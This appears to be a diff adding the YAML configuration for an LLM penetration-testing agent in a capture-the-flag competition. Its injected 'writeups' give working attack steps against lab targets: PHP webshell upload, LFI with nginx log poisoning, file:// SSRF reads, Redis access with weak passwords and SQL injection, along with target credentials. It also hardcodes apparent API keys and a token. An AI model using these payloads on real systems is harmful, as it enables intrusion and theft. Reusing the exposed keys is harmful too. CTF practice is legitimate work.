@@ -1,0 +1,188 @@
+# ╔══════════════════════════════════════════════════════════════╗
+# ║        渗透测试 Agent — 竞赛配置 （config.yml）              ║
+# ╚══════════════════════════════════════════════════════════════╝
+
+# ─── 模型池 ─────────────────────────────────────────────────────
+# 可配置多组 LLM，供不同 agent / wave 使用
+# id 用于引用，priority 决定自动分配顺序（数字越小越优先）
+model_pool:
+  - id: minimax
+    # 比赛服务器: base_url: "http://10.0.0.24/59_7ilkx0w4/v1"
+    base_url: "https://tokenhub.tencentmaas.com/v1"
+    api_key: "sk-AqsqydSTtPi4lHQK51Pxi9kccYcp66Di0trkJOeoIOEfnQt7"
+    model: "ep-jsc7o0kw"
+    thinking: false
+    priority: 1
+    max_concurrent: 20
+
+  - id: claude-opus
+    # 比赛服务器: base_url: "http://10.0.0.24/59_nay49l0n/v1"
+    base_url: "https://pureopus.cc"
+    api_key: "sk-jsxEduk58ixjU1nekHZ88oVzlPLQNLqXj2QHQzr4vuCG4fyO"
+    model: "claude-opus-4-6"
+    format: "anthropic"
+    thinking: false
+    priority: 2
+    max_concurrent: 10
+
+# ─── 模型分配 ─────────────────────────────────────────────────────
+# 指定不同角色的 agent 使用哪个模型池条目
+# decision: Supervisor / Planner / Mapper（决策层）
+# worker:   所有 Specialist Worker agent（执行层）
+# default:  兜底（未指定角色时）
+model_assignment:
+  decision: "minimax" #"claude-opus"
+  worker: "minimax"
+  default: "minimax"
+
+# ─── 竞赛设置 ───────────────────────────────────────────────────
+competition:
+  enabled: true
+  server: "http://10.0.0.44:8000"
+  token: "b8257f7c084eeb4a23c150e7186be1ce59824f8e184f601e1844753ab2d681e2"
+  start_delay_min: 5               # DA启动后热身等待时间（分钟），0=立即开始
+  duration_min: 0                  # 比赛总时长（分钟），0=不限制
+  challenge_timeout_min: 60        # 每道题超时时间（分钟）
+  order: "easy_first"              # 做题顺序：easy_first / hard_first / platform
+  max_parallel: 3                  # 最大并行任务数（对应容器数量）
+  target_levels: [3, 4]            # 只打第三和第四赛区
+
+# ─── Agent 默认参数 ─────────────────────────────────────────────
+agent_defaults:
+  initial_rounds: 3
+  initial_commands: 32
+  command_timeout_sec: 60
+  llm_timeout_sec: 240
+  llm_max_retries: 10
+  stdout_limit: 10000
+  round_timeout_sec: 1200
+  knowledge_top_k: 3
+  max_rounds_ceiling: 6
+  max_commands_ceiling: 72
+
+  # 按难度分级 — wave 0 用 initial_*, 重试时用 max_*
+  difficulty_params:
+    easy:
+      initial_rounds: 2
+      initial_commands: 32
+      max_rounds: 4
+      max_commands: 64
+    medium:
+      initial_rounds: 3
+      initial_commands: 32
+      max_rounds: 6
+      max_commands: 48
+    hard:
+      initial_rounds: 4
+      initial_commands: 48
+      max_rounds: 6
+      max_commands: 72
+
+# ─── 多 Agent 并行设置 ─────────────────────────────────────────
+parallel:
+  default_agents_per_challenge: 1
+  max_agents_per_challenge: 2
+  max_total_concurrent: 6
+  max_instances: 3                 # 平台最大同时运行实例数
+  max_retries: 1                   # 最大重试次数（含提示注入的一次）
+
+# ─── 题目特定配置（可选覆盖）────────────────────────────────────
+# 按题目 code 配置。未列出的题目使用默认值
+# `bootstrap_writeups` 仅建议给多 flag 题使用：
+# 用来预注入"历史已拿到 flag 的复现路径"，但不影响当前平台计分。
+challenge_overrides:
+  "6RmRST2HkeTbwgbyMJaN":
+    bootstrap_writeups:
+      - title: "后台上传拿 webshell"
+        writeup: |-
+          1. POST /admin/login.php 使用 admin / Admin@123 登录后台。
+          2. GET /admin/upload.php，正则提取隐藏字段 csrf_token。
+          3. 上传 `<?php echo "ENOCH_DEBUG_OK"; system($_GET["cmd"]); ?>`，文件名直接用 test.phtml，MIME 伪装为 image/jpeg；返回路径 /uploads/test.phtml。
+          4. 直接访问 `http://10.0.161.122/uploads/test.phtml?cmd=cat+/challenge/flag1.txt` 可读取当前轮次的第一个 flag。
+          5. 已验证内网线索：webshell 执行 `ip addr show` 可见 172.20.0.2/16；小范围探测已知 172.20.0.3:8080、172.20.0.4:3306、172.20.0.4:6379 存活，后续 flag 往这些内网节点打。
+      - title: "Redis 认证后读取 corporate_secret 拿 flag2"
+        writeup: |-
+          前置条件：已有 webshell `/uploads/test.phtml`，内网可达 172.20.0.3:6379 (Redis)。
+          1. 通过 webshell 上传一个 PHP 脚本用 `stream_socket_client` 连接 Redis 172.20.0.3:6379。
+          2. Redis 需要认证，密码为 `12345678`（可通过读源码或常见弱口令爆破得到）。发送 `AUTH 12345678\r\n`。
+          3. 认证成功后执行 `KEYS *\r\n` 枚举所有键，重点关注含 secret/flag/config 字样的键。
+          4. 执行 `GET corporate_secret\r\n`，返回值即为 flag。
+          5. 同时注意 Redis 中的其他配置键：config:db_host、config:db_port、config:oa_server 提供了更多内网线索。
+          6. OA 系统在 172.20.0.4:8080，为锐安科技 OA，有动态验证码登录页，可用 Flask session cookie 解码验证码明文。
+
+  "K7kbx40FbhQNODZkS":
+    bootstrap_writeups:
+      - title: "proxy.php 任意文件读取拿入口 flag"
+        writeup: |-
+          1. 目录枚举能发现 /proxy.php，直接访问会提示 `proxy.php?url=http://目标地址`。
+          2. 先用 `curl "http://10.0.161.122/proxy.php?url=file:///etc/passwd"` 确认 file:// 任意文件读取成立。
+          3. 再读 `file:///var/www/html/proxy.php` 可见 session 鉴权判断体是空的，因此未登录也能用。
+          4. 读 `file:///var/www/html/admin/index.php`，源码直接暴露 `$flag1_file = '/challenge/flag1.txt'`。
+          5. 最后请求 `curl "http://10.0.161.122/proxy.php?url=file:///challenge/flag1.txt"` 可读取当前轮次的一个 flag。
+      - title: "顺序探测 challenge 目录的后续 flag"
+        writeup: |-
+          1. 复用 /proxy.php 的 file:// 任意文件读取能力，不需要额外登录。
+          2. 在拿到 flag1 后直接顺序探测 /challenge/flag2.txt，命令：`curl "http://10.0.161.122/proxy.php?url=file:///challenge/flag2.txt"`。
+          3. `/challenge/flag2.txt` 可直接读出当前轮次的后续 flag；/challenge/flag3.txt 当时不存在。
+          4. 后续继续打的优先线索：读 `file:///var/www/html/admin/settings.php` 可见数据库里有 `internal_hosts`；读 `file:///var/www/html/common/db.php` 可得 MySQL 凭据 `webapp:webapp123`；读 `file:///var/www/html/admin/articles.php` 可见 `action=edit&id=` 存在直接拼接 SQL 的注入点。
+      - title: "articles.php SQL 注入 + MySQL 直连读取内网主机与后续 flag"
+        writeup: |-
+          前置条件：已有 proxy.php file:// 任意文件读取，已知 MySQL 凭据 webapp:webapp123，数据库名 corporate_site。
+          1. 读源码确认注入点：`admin/articles.php` 中 `action=edit&id=` 参数直接拼接到 SQL（`UPDATE articles SET views = views + 1 WHERE id = $id` 和 `SELECT * FROM articles $where`），无参数化。
+          2. 利用注入读取 internal_hosts 表：通过 UNION SELECT 或基于时间的盲注从 `internal_hosts` 表提取内网 IP 列表。
+          3. 也可直接连 MySQL（如果 3306 对外可达）：`mysql -h TARGET -u webapp -pwebapp123 corporate_site -e "SELECT * FROM internal_hosts"`。
+          4. 9000 端口疑似 PHP-FPM，如果可达则可尝试 FastCGI 攻击拿 RCE。
+          5. 拿到 internal_hosts 后，用 proxy.php 的 http:// 协议对内网节点逐一探测和渗透，寻找剩余 flag。
+
+  "2ihdUTWqg7iVcvvD7GAZzOadCxS":
+    bootstrap_writeups:
+      - title: "services.php LFI + nginx 日志投毒拿 RCE"
+        writeup: |-
+          1. 题眼在 `services.php?lang=`；`../` 会被过滤，但 `....//` 双写绕过后可读任意文件，先用 `lang=....//....//....//....//etc/passwd` 确认 LFI。
+          2. 继续读 `lang=....//....//....//....//var/log/nginx/access.log`，确认 nginx 访问日志可被包含。
+          3. 访问首页时把 User-Agent 设为 `<?php system($_GET['cmd']); ?>`，完成 access.log 投毒。
+          4. 再次包含 access.log，并追加 `&cmd=id`，命令：`curl "http://10.0.161.120/services.php?lang=....//....//....//....//var/log/nginx/access.log&cmd=id"`，可得到 www-data 权限的命令执行。
+          5. 用同一路径执行 `find / -maxdepth 3 -name '*flag*' -type f 2>/dev/null` 和 `cat /challenge/flag1.txt` 获取当前轮次的入口 flag。
+          6. 题目提示里明确要求继续看网段信息和 SSH 服务，拿到 shell 后优先执行 `ip addr`, `ss -lntp`, `find / -name 'id_rsa*' -o -name 'known_hosts' 2>/dev/null`，为后续内网与 SSH 横向做准备。
+      - title: "tunnel.php 内网转发拿管理面板泄露的 corporate_secret"
+        writeup: |-
+          前置条件：已通过 LFI+日志投毒获得 www-data RCE。
+          1. RCE 后枚举 web 目录：`find /var/www/html -type f -name '*.php' | head -30`，发现 `/var/www/html/backup/tunnel.php` 和 `ssh_users.txt`。
+          2. `tunnel.php` 提供两个功能：`?action=scan&host=IP&ports=22,80,8080,...` 端口扫描，以及 `?action=http&url=URL` HTTP 代理转发。
+          3. 用 scan 功能扫描内网：`curl "http://TARGET/backup/tunnel.php?action=scan&host=172.18.0.3&ports=22,80,8080,3306,5432,6379"`，发现 172.18.0.3:8080 开放。
+          4. 通过 http 功能访问内网管理面板：`curl "http://TARGET/backup/tunnel.php?action=http&url=http://172.18.0.3:8080/api/status"`，返回 Gunicorn 托管的运维面板信息（network.ip=192.168.20.30 等）。
+          5. 继续读敏感接口：`curl "http://TARGET/backup/tunnel.php?action=http&url=http://172.18.0.3:8080/api/config"`，JSON 响应中直接包含 `corporate_secret` 字段，值即为 flag。
+          6. 额外线索：api/config 还返回 API key（backup=td-bak-key-7c9d1f, monitor=td-mon-key-a8f3e2），ssh_users.txt 包含用户列表 root/admin/devops/guest/monitor，172.18.0.1:22 和 172.18.0.4:22 为已知 SSH 节点。
+
+# ─── 沙箱 ──────────────────────────────────────────────────────
+sandbox:
+  container: "mcp-sandbox"           # 默认单容器（手动模式）
+  containers:                         # 多容器池（竞赛并发用）
+    - "mcp-sandbox-1"
+    - "mcp-sandbox-2"
+    - "mcp-sandbox-3"
+  image: "tpt-kali-sandbox:latest"
+  workdir: "/tmp/workspace"
+  base_port: 8089                    # sandbox-1→8089, sandbox-2→8090, sandbox-3→8091
+
+# ─── Web UI ─────────────────────────────────────────────────────
+web:
+  host: "0.0.0.0"
+  port: 8088
+
+# ─── 上下文管理 ───────────────────────────────────────────────────
+context_limits:
+  # per-model 上下文窗口大小（token），用于预算控制
+  model_context_windows:
+    "ep-jsc7o0kw": 128000        # MiniMax
+    "claude-opus-4-6": 200000    # Claude Opus
+    default: 128000              # 未列出模型的默认值
+  # Worker agent 上下文预算占窗口百分比（留余量给输出）
+  budget_ratio: 0.75
+  # 滑动窗口触发阈值
+  max_messages: 24
+  max_estimated_tokens: 40000
+  # 保留最近 N 轮完整对话
+  keep_recent_turns: 8
+  # 渗透记忆体最大导出字符数
+  memory_export_max_chars: 2000
